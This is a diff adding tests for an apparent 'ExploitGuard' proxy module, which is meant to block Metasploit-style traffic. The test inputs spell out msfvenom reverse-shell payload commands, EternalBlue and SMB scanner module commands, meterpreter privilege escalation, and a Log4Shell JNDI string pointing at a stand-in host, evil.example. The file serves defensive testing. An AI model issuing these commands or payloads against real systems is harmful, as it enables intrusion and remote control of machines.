@@ -1240,4 +1240,68 @@ await ok("proxy ad path: sharphound payload + hash leak blocked, normal passes",
   } finally { bot.stop(); bot.server.close(); target.close(); }
 });
 
+// Exploit Guard (Metasploit-style exploit defence)
+await ok("exploit guard: framework commands/payloads/modules blocked, discussion passes", () => {
+  const g = new m.ExploitGuard({}, () => {});
+  assert.equal(g.decide({ path: "/api/x", bodyText: "msfvenom -p windows/meterpreter/reverse_tcp LHOST=1.2.3.4 -f exe" }).allow, false);
+  assert.equal(g.decide({ path: "/api/x", bodyText: "use exploit/windows/smb/ms17_010_eternalblue" }).allow, false);
+  assert.equal(g.decide({ path: "/api/x", bodyText: "set RHOSTS 10.0.0.5 then exploit" }).allow, false);
+  assert.equal(g.decide({ path: "/api/x", bodyText: "meterpreter > getsystem" }).allow, false);
+  assert.equal(g.decide({ path: "/api/x", bodyText: "auxiliary/scanner/smb/smb_ms17_010 RHOSTS=10.0.0.0/24 run" }).allow, false);
+  assert.equal(g.decide({ path: "/msfconsole" }).allow, false);
+  assert.equal(g.decide({ path: "/search", query: "q=${jndi:ldap://evil.example/a}" }).allow, false);
+  assert.equal(g.decide({ path: "/api/comment", bodyText: "How do we patch against Metasploit and Meterpreter?" }).allow, true);
+  assert.equal(g.decide({ path: "/about", bodyText: "Our payload of groceries arrived" }).allow, true);
+  const own = new m.ExploitGuard({ allowPaths: ["/internal/pentest"] }, () => {});
+  assert.equal(own.decide({ path: "/internal/pentest/run", bodyText: "use exploit/multi/handler" }).allow, true);
+});
+await ok("exploit exposure audit: exposed services/EOL flagged, hardened passes", () => {
+  const weak = m.auditExploitExposure("SMBv1 enabled, RDP 3389 exposed to internet, MySQL 3306 public, Windows 7 workstations, default password on router");
+  assert.equal(weak.ok, false);
+  assert.ok(weak.findings.some((f) => f.severity === "critical"));
+  assert.ok(weak.findings.length >= 6);
+  const strong = m.auditExploitExposure("patch management with automatic updates, EDR on all endpoints, vulnerability scanning monthly, egress allowlist, least privilege no local admin, immutable backups with restore drill, SMB3 only, RDP via VPN");
+  assert.equal(strong.ok, true);
+  assert.equal(strong.findings.length, 0);
+});
+await ok("exploit guard: session-output responses blocked, config-off refused", () => {
+  const g = new m.ExploitGuard({}, () => {});
+  assert.equal(g.decideResponse({ path: "/x", bodyText: "Meterpreter session 1 opened (10.0.0.2:4444 -> 10.0.0.5:49152)" }).block, true);
+  assert.equal(g.decideResponse({ path: "/about", bodyText: "Welcome" }).block, false);
+  assert.equal(m.validateConfig({ target: "http://127.0.0.1:3000",
+    exploitGuard: { mode: "off" } }).errors.length >= 1, true);
+});
+await ok("proxy exploit: msfvenom body + log4shell query + session leak blocked, normal passes", async () => {
+  const target = createServer((req, res) => { req.resume(); req.on("end", () => {
+    if (req.url === "/msfleak") { res.writeHead(200, { "content-type": "text/plain" });
+      return res.end("Meterpreter session 2 opened"); }
+    res.writeHead(200, { "content-type": "text/plain" }); res.end("site"); }); });
+  await new Promise((r) => target.listen(0, "127.0.0.1", r));
+  const bot = m.startBot({ port: 0, target: `http://127.0.0.1:${target.address().port}`,
+    allowedHosts: ["good.example"], logFile: join(tmp, "bot-exploit.log"),
+    blockFile: join(tmp, "blocks-exploit.json"), agentGuard: { mode: "monitor" } });
+  await new Promise((r) => bot.server.once("listening", r));
+  const port = bot.server.address().port;
+  const send = (path, method = "GET", body = Buffer.alloc(0)) =>
+    new Promise((resolve, reject) => {
+      const req = httpRequest({ hostname: "127.0.0.1", port, path, method,
+        headers: { host: "good.example", "user-agent": "Mozilla/5.0",
+          "content-type": "application/json", "content-length": body.length } },
+        (res) => { let data = ""; res.on("data", (c) => data += c);
+          res.on("end", () => resolve({ status: res.statusCode, data })); });
+      req.on("error", reject); req.end(body); });
+  try {
+    assert.equal((await send("/api/comment", "POST",
+      Buffer.from(JSON.stringify({ q: "msfvenom -p linux/x64/shell_reverse_tcp -f elf" })))).status, 403);
+    assert.equal((await send("/search?q=" + encodeURIComponent("${jndi:ldap://evil.example/x}"))).status, 403);
+    const leak = await send("/msfleak");
+    assert.equal(leak.status, 502);
+    assert.ok(!leak.data.includes("Meterpreter"));
+    assert.equal((await send("/api/comment", "POST",
+      Buffer.from(JSON.stringify({ q: "how do we patch servers?" })))).status, 200);
+    assert.ok(bot.exploitGuard.stats().denied >= 2);
+    assert.ok(bot.exploitGuard.stats().responseBlocked >= 1);
+  } finally { bot.stop(); bot.server.close(); target.close(); }
+});
+
 console.log(`\n${passed} passed, 0 failed`);
